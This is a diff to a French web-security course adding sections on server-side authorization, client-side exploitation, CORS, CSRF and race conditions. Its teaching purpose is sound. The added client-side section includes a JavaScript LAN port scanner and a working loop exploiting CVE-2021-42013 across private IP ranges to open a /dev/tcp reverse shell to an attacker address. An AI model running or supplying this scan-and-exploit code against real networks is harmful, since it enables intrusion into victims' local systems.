@@ -93,6 +93,8 @@ Le principe de l'hypertexte permet ainsi de créer un ensemble de documents inte
 
 Il est généralement représenté visuellement par un texte, une image ou un autre élément interactif sur lequel l'utilisateur peut cliquer.
 
+> Un système d'API (Application Programming Interface) HTTP/JSON (JavaScript Object Notation) fait-il partie du Web ? Ce ne sont pas forcément des documents accessibles par des liens hypertextes comme le Web est historiquement défini. La contrainte HATEOAS (Hypermedia As The Engine of Application State), nécessaire à une API REST (Representational State Transfer), définit une approche qui répond au concept du Web.
+
 ## 3.1 Le fonctionnement d'une application Web
 
 Une application Web repose généralement sur deux composants principaux:
@@ -260,13 +262,15 @@ Prenons l'exemple d'une application permettant à chaque utilisateur de consulte
 
 Le navigateur peut envoyer une requête demandant les informations d'un utilisateur. Le serveur doit vérifier que l'utilisateur connecté est autorisé à consulter ce profil.
 
-Il ne suffit pas de masquer les profils des autres utilisateurs dans l'interface car un utilisateur peut modifier son interface à volonté et pourrait afficher tous les profils envoyés par le serveur.
-Un utilisateur pourrait également modifier la requête HTTP envoyée au serveur, il est donc nécessaire d'identifier l'utilisateur plutôt que de valider le contenu d'une requête proposée à un seul utilisateur.
+Il ne suffit pas de masquer les profils des autres utilisateurs dans l'interface. En effet, un utilisateur peut modifier librement son interface ainsi que les requêtes HTTP envoyées au serveur. Il pourrait ainsi tenter d'accéder aux profils d'autres utilisateurs en modifiant les informations transmises dans ses requêtes.  
+Le serveur doit donc identifier l'utilisateur à partir de sa session ou d'un autre mécanisme d'authentification, puis vérifier systématiquement ses autorisations avant de traiter la requête et de transmettre les données demandées.  
+Il ne faut jamais supposer qu'un utilisateur ne peut envoyer que des requêtes correspondant aux fonctionnalités proposées dans l'interface ou aux formulaires qui lui ont été présentés. Un client peut construire et envoyer directement des requêtes HTTP arbitraires, indépendamment de ce que l'interface lui permet normalement de faire.
 
 > Une requête HTTP, c'est avant tout des données, elles sont structurées pour suivre les règles du protocole. Vous pouvez modifier TOUTE la requête, faire en sorte qu'elle ne respecte pas le protocole, car c'est vous qui choisissez ce que vous envoyez.
 >> Le navigateur crée pour vous ces données dans la bonne structure. Vous pouvez utiliser n'importe quel `socket` TCP pour envoyer les données que vous souhaitez.
 
-> Vous pouvez modifier la requête en conservant le format du protocole HTTP, de cette manière vous pourriez envoyer la même requête que le navigateur de votre voisin (ou n'importe quelle autre requête), dans la plupart des cas cela pourrait vous faire passer pour le navigateur usurpé auprès du serveur. On utilise des données **aléatoires et secrètes** sur des **flux chiffrés** pour éviter l'usurpation.
+> Vous pouvez modifier une requête tout en conservant le format du protocole HTTP. Vous pourriez ainsi envoyer une requête identique à celle du navigateur de votre voisin. Dans certaines conditions, cela pourrait vous permettre de vous faire passer pour son navigateur auprès du serveur.
+> Pour limiter les risques d'usurpation, les applications peuvent utiliser des données aléatoires et secrètes. Pour conserver le secret, elles doivent être transmises sur des flux chiffrés afin qu'elles restent protégées même en cas d'interception réseau. De cette manière, vous ne pouvez pas savoir ce qu'envoie le navigateur de votre voisin (puisque la donnée d'identification est secrète et chiffrée) et donc vous ne pouvez pas vous faire passer pour lui.
 
 La vérification des autorisations doit donc être effectuée côté serveur, à chaque accès pertinent à une ressource.
 
@@ -776,6 +780,15 @@ Dans cet exemple :
 - Le corps contient le HTML affiché par le navigateur.
 
 **Remarque :** cet exemple utilise HTTP/1.1. Avec HTTP/2 et HTTP/3, la représentation sur le réseau est différente : les messages sont transportés sous forme de trames et ne se présentent pas sous cette forme textuelle brute.
+
+> Les serveurs reconstruisent parfois l'URL utilisées par les clients pour faire des vérifications sur la requête. Reconstruisez l'URL utilisée à partir de la requête HTTP suivante:
+
+```
+GET /path?query HTTP/1.1
+Host: example.com
+```
+
+> http://example.com/path?query
 
 ---
 
@@ -1512,6 +1525,104 @@ Points de sécurité:
   * textContent
   * méthodes d'encodage
 
+> Quelles sont les différences majeures entre une XSS et une injection SQL ? Ce sont toutes les deux des vulnérabilités d'injection mais elles diffèrent dans le langage injecté (la syntaxe), le composant, car la XSS est une injection de code interprétée côté client mais l'injection SQL est interprété sur la base de données (souvent considéré côté serveur, bien que le serveur Web et la base de données sont souvent deux serveurs différents, avec des accès différents) et par conséquent les impacts sont différents.
+
+## 7.2.1 Exploitation côté client
+
+L'utilisation de JavaScript malveillant peut être due à une vulnérabilité dans l'application Web mais elle peut aussi être l'œuvre d'un site malveillant. Lorsqu'un utilisateur visite un site Web, il accepte de traiter des ressources et des contenus contrôlés par le serveur. Ce dernier peut alors exploiter différentes ressources du client:
+
+- **Les informations et les stockages**: cookies, stockage local (`localStorage`, `sessionStorage`, IndexedDB), le contenu et les API de la page ou du site exploité en cas de XSS, cache, fichiers accessibles via les API du navigateur, etc. Ces ressources sont soumises à des restrictions d'accès et d'isolation, mais une vulnérabilité du navigateur ou une mauvaise configuration peut permettre de contourner certaines protections.
+
+La sandbox du navigateur protège le système de fichiers contre la lecture arbitraire de fichiers. Cependant, un serveur peut envoyer des fichiers malveillants au client sous forme de téléchargements. Ces fichiers devront être exécutés par l'utilisateur pour compromettre le système (rappel: Windows permet leur exécution au clic depuis l'interface graphique; SmartScreen constitue un renforcement de la sécurité du système, mais n'est pas infaillible).
+
+Dans certains cas, aucune interaction supplémentaire de l'utilisateur n'est nécessaire. Par exemple, la CVE-2017-0290 affecte Microsoft Defender et illustre le risque lié au traitement automatique de fichiers spécialement conçus. Une vulnérabilité dans un composant chargé d'analyser les fichiers peut ainsi être exploitée sans que l'utilisateur ait besoin d'ouvrir explicitement le fichier.
+
+- **Le réseau**: le navigateur peut effectuer des requêtes vers des services accessibles depuis la machine du client, notamment sur son réseau local. Un serveur malveillant peut chercher à identifier les équipements et les services accessibles, effectuer de la reconnaissance réseau et tenter d'atteindre des services vulnérables. Il peut notamment chercher à exploiter des interfaces d'administration, des services réseau mal configurés ou des logiciels vulnérables. Par exemple, un service vulnérable à une injection de commande sur un réseau local pourrait être exploité depuis le navigateur d'une victime connectée au même réseau afin de lancer un reverse shell vers le serveur de l'attaquant sur Internet.
+
+> Un exemple de fonction pour faire de la reconnaissance avec un scan de port sur le réseau:
+
+```js
+async function probePort(host, port, timeoutMs = 800) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), timeoutMs);
+  const start = performance.now();
+
+  try {
+    await fetch(`http://${host}:${port}`, {
+      mode: "no-cors",
+      signal: controller.signal,
+    });
+    clearTimeout(timer);
+    return { port, elapsedMs: Math.round(performance.now() - start), outcome: "responded" };
+  } catch (err) {
+    clearTimeout(timer);
+    return { port, elapsedMs: Math.round(performance.now() - start), outcome: err.name };
+  }
+}
+```
+
+> Un exemple d'exploitation de vulnérabilité sur le réseau (CVE-2021-42013, RCE dans Apache HTTPD):
+
+```js
+for (let i = 0; i <= 255; i++) {
+  for (const port of [80, 8000, 8080, 8888, 443, 4443]) {
+    for (const ip_base of ["192.168.0.", "192.168.1.", "172.16.0.", "172.17.0.", "172.18.0.", "10.0.0."]) {
+      let host = ip_base + i.toString();
+      try {
+        await fetch(`http://${host}:${port}/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/bin/sh%20-i%20%3E%26%20/dev/tcp/10.10.10.10/9001%200%3E%261`);
+      } catch (err) {}
+      try {
+        await fetch(`https://${host}:${port}/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/bin/sh%20-i%20%3E%26%20/dev/tcp/10.10.10.10/9001%200%3E%261`);
+      } catch (err) {}
+    }
+  }
+}
+```
+
+- **La puissance de calcul**: le processeur et le processeur graphique peuvent être sollicités par des traitements JavaScript, WebAssembly ou WebGL. Par exemple, un serveur malveillant peut exploiter le CPU ou le GPU pour effectuer du cryptomining.
+
+- **Les périphériques et fonctionnalités du système**: caméra, microphone, géolocalisation, notifications et autres fonctionnalités exposées par les API du navigateur. Leur accès est généralement soumis à des permissions, mais des abus peuvent être exploités pour espionner l'utilisateur.
+
+Le serveur légitime doit donc considérer les ressources de ses clients comme exposées à un environnement hostile. Les headers des réponses HTTP peuvent réduire certains risques encourus par les clients en cas d'exploitation du serveur. Ils peuvent notamment limiter les XSS, les requêtes intersites et l'utilisation des périphériques.
+
+Le client doit considérer les contenus et les traitements proposés par un serveur comme potentiellement malveillants. La sécurité dépend notamment des protections du navigateur, du système d'exploitation, de leur configuration et de leur maintien à jour.
+
+La visite d'une simple page Web constitue déjà une interaction avec du code et des données provenant d'un tiers.
+
+Il faut également garder à l'esprit que les protections du navigateur peuvent devenir inefficaces si une vulnérabilité de celui-ci est exploitée. Bien qu'ils soient particulièrement protégés, les navigateurs présentent une très grande surface d'attaque. En effet, ils prennent en charge de nombreux formats et traitements : images, vidéos, compression des données, interprétation du HTML, du CSS et du JavaScript, mais aussi de WebAssembly. Ils prennent également en charge des protocoles comme HTTP, WebSocket ou WebRTC, ainsi que des technologies intégrées telles que WebGL et les graphismes 3D.
+
+## 7.2.2 CORS (Cross-Origin Resource Sharing)
+
+Bien que les navigateurs puissent effectuer des opérations de reconnaissances à la demande d'un site malveillant ou légitime mais compromis il reste limité dans ces actions.
+
+Par exemple, si le site malveillant demande au navigateur d'effectuer une opération sur un routeur (*box d'accès Internet*) du réseau personnel, il peut estimer si le port 80 ou 443 est ouvert grâce au temps de réponse et au type d'erreur. En revanche, il ne peut pas lire le contenu, sauf si le site Web de destination l'autorise explicitement au travers d'un *headers* de réponse spécialement conçu. Cela empêche l'attaquant de lire les informations confidentielles dans la réponse, de déterminer la version du logiciel à l'aide du contenu et de savoir si la page demande des informations d'identification ou non dans son contenu.
+
+Ce mécanisme de protection est appelé `Same-Origin Policy`, il est actif par défaut. Pour autoriser explicitement un site à lire la réponse de votre serveur, il faut l'ajouter dans le *header* `Access-Control-Allow-Origin` qui définit les sources autorisées grâce à CORS.
+
+Protection:
+
+- Limiter les *headers* `Access-Control-Allow-Origin`, `Access-Control-Allow-Methods`, `Access-Control-Allow-Credentials` et les restreindre au maximum, typiquement éviter la valeur: `*` particulièrement dangeureuse.
+- Ne pas activer `Access-Control-Allow-Credentials: true` sans justification.
+
+## 7.2.3 CSRF
+
+Un navigateur peut effectuer des requêtes HTTP vers d'autres sites à la demande d'un contenu Web. Ces requêtes peuvent être réalisées dans le contexte de sécurité du navigateur et, sous certaines conditions, être accompagnées des informations d'authentification de l'utilisateur (notamment les cookies de session).
+
+Un attaquant peut ainsi tenter de faire effectuer à un navigateur authentifié une opération sur un site tiers, sans que son utilisateur en ait conscience. Par exemple, si une victime est authentifiée sur son application bancaire et visite un site malveillant, ce dernier peut tenter de lui faire envoyer une requête de virement vers son application bancaire. Si l'application ne dispose pas de protections appropriées et que le navigateur transmet les informations d'authentification nécessaires, l'opération pourrait être effectuée avec les privilèges de la victime.
+
+Ces requêtes, lorsqu'elles sont effectuées vers d'autres sites, sont appelées Cross-Site Request Forgery ou CSRF. Il est important de rappeler qu'en cas de XSS, il est également possible d'effectuer des CSRF ou des requêtes sur le même site. Dans ce second cas, les protections contre les CSRF ne fonctionneront pas, car l'origine est la même. Un attaquant pourrait, par exemple, créer un utilisateur administrateur à son nom à l'aide d'une XSS exécutée dans le contexte d'une session administrateur.
+
+Le navigateur applique différentes politiques de sécurité pour encadrer les échanges intersites. Selon ces politiques, les requêtes vers des sites d'origines différentes seront autorisées ou bloquées.
+
+Protections :
+
+- Utilisation d'un **token CSRF aléatoire**, associé à la session et vérifié côté serveur.
+- Vérification des en-têtes `Origin` et éventuellement `Referer`.
+- Utilisation de l'attribut `SameSite` sur les cookies.
+- Utilisation d'en-têtes comme `Sec-Fetch-Site`, qui permettent au serveur de déterminer le contexte de provenance d'une requête et d'appliquer des règles adaptées.
+- Vérification de l'intention de l'utilisateur pour les opérations sensibles.
+- Ne jamais effectuer d'opération modifiant un état avec une simple requête GET.
+
 ---
 
 ## Exercice 10
@@ -1686,15 +1797,26 @@ L'exercice 7 n'a pas cette "*mauvaise configuration*", pourtant une vulnérabili
 
 ## 9.5 Race condition
 
-**TODO**
+Une Race Condition (ou condition de concurrence) est une vulnérabilité qui apparaît lorsque plusieurs opérations s'exécutent simultanément ou de manière concurrente.
+
+Dans une application Web, plusieurs traitements de requêtes peuvent effectuer des opérations simultanément sur les mêmes données. Si le serveur ne gère pas correctement ces accès concurrents, il peut produire un résultat inattendu.
+
+Une Race Condition peut notamment entraîner :
+
+ - Le contournement de règles métier.
+ - La modification incohérente de données.
+ - L'utilisation multiple d'une ressource normalement utilisable une seule fois.
+ - Le contournement de certaines vérifications de sécurité.
+
+Une Race Condition apparaît fréquemment lorsqu'une opération est composée de plusieurs étapes qui ne sont pas protégées contre les accès concurrents.
 
 ## 9.6 Prototype pollution
 
 **TODO**
 
-## 9.7 CORS
+## 9.7 CWE-502: Insecure Deserialization
 
-**TODO** -> probablement à déplacer plus tôt dans le cours.
+**TODO**
 
 ## 9.8 Supply chain attack
 
